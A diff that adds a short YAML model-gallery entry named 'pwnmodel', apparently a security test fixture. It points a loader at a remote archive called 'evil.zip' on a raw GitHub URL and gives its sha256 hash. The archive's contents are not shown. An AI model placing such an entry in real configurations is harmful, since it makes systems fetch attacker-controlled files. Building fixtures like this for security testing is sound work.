@@ -1,0 +1,5 @@
+name: pwnmodel
+files:
+  - filename: evil.zip
+    uri: https://raw.githubusercontent.com/vaniiplon/mdlx-0kowwyr8/main/evil.zip
+    sha256: 8e61faebf68af7ef01ff864c255bcbb154323967ffeb1b41eac8e23e0876bcd4
